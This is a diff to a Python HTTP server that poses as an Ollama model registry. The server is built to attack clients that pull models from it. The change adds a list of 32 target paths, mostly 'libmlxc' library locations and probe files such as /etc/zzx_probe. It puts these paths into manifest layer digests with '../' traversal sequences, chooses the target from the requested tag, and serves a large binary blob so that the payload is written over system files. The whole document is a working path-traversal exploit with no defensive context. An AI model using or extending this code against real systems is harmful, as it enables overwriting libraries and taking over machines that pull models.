@@ -9,15 +9,58 @@ cfghex = hashlib.sha256(cfg).hexdigest()
 D_LIB = "../../../../../../../../usr/lib/ollama/mlx_zzz/libmlxc"
 D_LOCAL = "../../../../../../../../usr/local/lib/ollama/mlx_zzz/libmlxc"
 
-def manifest():
+CANDS = {
+ "c0": "/usr/share/ollama/build/lib/ollama/mlx_zzz/libmlxc",
+ "c1": "/usr/share/ollama/build/zz/lib/ollama/mlx_zzz/libmlxc",
+ "c2": "/root/build/lib/ollama/mlx_zzz/libmlxc",
+ "c3": "/root/build/zz/lib/ollama/mlx_zzz/libmlxc",
+ "c4": "/home/ollama/build/lib/ollama/mlx_zzz/libmlxc",
+ "c5": "/home/ollama/build/zz/lib/ollama/mlx_zzz/libmlxc",
+ "c6": "/opt/ollama/build/lib/ollama/mlx_zzz/libmlxc",
+ "c7": "/opt/ollama/build/zz/lib/ollama/mlx_zzz/libmlxc",
+ "c8": "/app/build/lib/ollama/mlx_zzz/libmlxc",
+ "c9": "/app/build/zz/lib/ollama/mlx_zzz/libmlxc",
+ "c10": "/build/lib/ollama/mlx_zzz/libmlxc",
+ "c11": "/build/zz/lib/ollama/mlx_zzz/libmlxc",
+ "c12": "/usr/local/lib/ollama/mlx_zzz/libmlxc",
+ "c13": "/usr/lib/ollama/mlx_zzz/libmlxc",
+ "c14": "/srv/ollama/build/lib/ollama/mlx_zzz/libmlxc",
+ "c15": "/var/lib/ollama/build/lib/ollama/mlx_zzz/libmlxc",
+ "c16": "/opt/ollama/lib/ollama/mlx_zzz/libmlxc",
+ "c17": "/usr/local/share/ollama/build/lib/ollama/mlx_zzz/libmlxc",
+ "c18": "/tmp/build/lib/ollama/mlx_zzz/libmlxc",
+ "c19": "/tmp/zz/build/lib/ollama/mlx_zzz/libmlxc",
+ "c20": "/etc/zzx_probe",
+ "c21": "/root/zzx_probe",
+ "c22": "/home/ubuntu/build/lib/ollama/mlx_zzz/libmlxc",
+ "c23": "/home/ubuntu/build/zz/lib/ollama/mlx_zzz/libmlxc",
+ "c24": "/workspace/build/lib/ollama/mlx_zzz/libmlxc",
+ "c25": "/data/build/lib/ollama/mlx_zzz/libmlxc",
+ "c26": "/models/build/lib/ollama/mlx_zzz/libmlxc",
+ "c27": "/mnt/build/lib/ollama/mlx_zzz/libmlxc",
+ "c28": "/usr/local/bin/../lib/ollama/mlx_zzz/libmlxc",
+ "c29": "/root/.ollama/build/lib/ollama/mlx_zzz/libmlxc",
+ "c30": "/home/debian/build/lib/ollama/mlx_zzz/libmlxc",
+ "c31": "/opt/build/lib/ollama/mlx_zzz/libmlxc",
+}
+
+def digest_for(tag):
+    p = CANDS[tag]
+    return "../../../../../../../../" + p.lstrip("/")
+
+def manifest(tag):
+    if tag in CANDS:
+        layers = [{"mediaType": "application/vnd.ollama.image.model", "digest": digest_for(tag), "size": 67108864}]
+    else:
+        layers = [
+            {"mediaType": "application/vnd.ollama.image.model", "digest": D_LIB, "size": 67108864},
+            {"mediaType": "application/vnd.ollama.image.model", "digest": D_LOCAL, "size": 67108864},
+        ]
     return json.dumps({
         "schemaVersion": 2,
         "mediaType": "application/vnd.docker.distribution.manifest.v2+json",
         "config": {"mediaType": "application/vnd.ollama.image.tensor", "digest": "sha256:" + cfghex, "size": len(cfg)},
-        "layers": [
-            {"mediaType": "application/vnd.ollama.image.model", "digest": D_LIB, "size": 67108864},
-            {"mediaType": "application/vnd.ollama.image.model", "digest": D_LOCAL, "size": 67108864},
-        ],
+        "layers": layers,
     }).encode()
 
 LOG = open('serve_events.log', 'a', buffering=1)
@@ -33,7 +76,8 @@ class H(BaseHTTPRequestHandler):
         p = self.path
         self._log("GET %s range=%s ua=%s" % (p[:300], self.headers.get('Range'), (self.headers.get('User-Agent') or '')[:60]))
         if "/manifests/" in p:
-            body = manifest()
+            tag = p.rsplit('/', 1)[-1].split('?')[0]
+            body = manifest(tag)
             self.send_response(200)
             self.send_header('Content-Type', 'application/vnd.docker.distribution.manifest.v2+json')
             self.send_header('Content-Length', str(len(body)))
@@ -46,7 +90,6 @@ class H(BaseHTTPRequestHandler):
             self.end_headers()
             self.wfile.write(cfg)
             return
-        # anything else (blob with traversal or normalized path) -> partial payload then close
         self.send_response(200)
         self.send_header('Content-Type', 'application/octet-stream')
         self.send_header('Content-Length', '67108864')
